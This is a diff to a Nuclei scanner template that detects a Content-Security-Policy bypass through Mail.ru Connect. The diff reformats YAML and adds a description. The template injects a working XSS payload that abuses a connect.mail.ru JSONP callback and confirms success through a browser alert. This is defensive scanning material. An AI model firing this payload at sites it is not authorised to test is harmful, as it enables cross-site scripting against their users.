@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,mailru-connect,vuln
 
+  description: The website's Content Security Policy (CSP) can be bypassed due to an issue with Mail.ru Connect. This weakens protection against web attacks like XSS, potentially allowing malicious code execution. The IT team should review and update the CSP and Mail.ru Connect integration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "mail.ru"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "mail.ru"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: mailru_connect_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: mailru_connect_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://connect.mail.ru/share_count?url_list=x&callback=1&func=alert"></script>'
+  payloads:
+    injection:
+    - '<script src="https://connect.mail.ru/share_count?url_list=x&callback=1&func=alert"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "mailru_connect_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "mailru_connect_csp_xss == true"
 # digest: 490a004630440220047b23ebefd331bb053177c3694a01b768521c53a1de2fe3841f70cc5094525902204450faa3de16abe8ea8f720d8b5395dc5f291ea1452e980c686433458e7f7cfd:922c64590222798bb761d5b6d8e72950
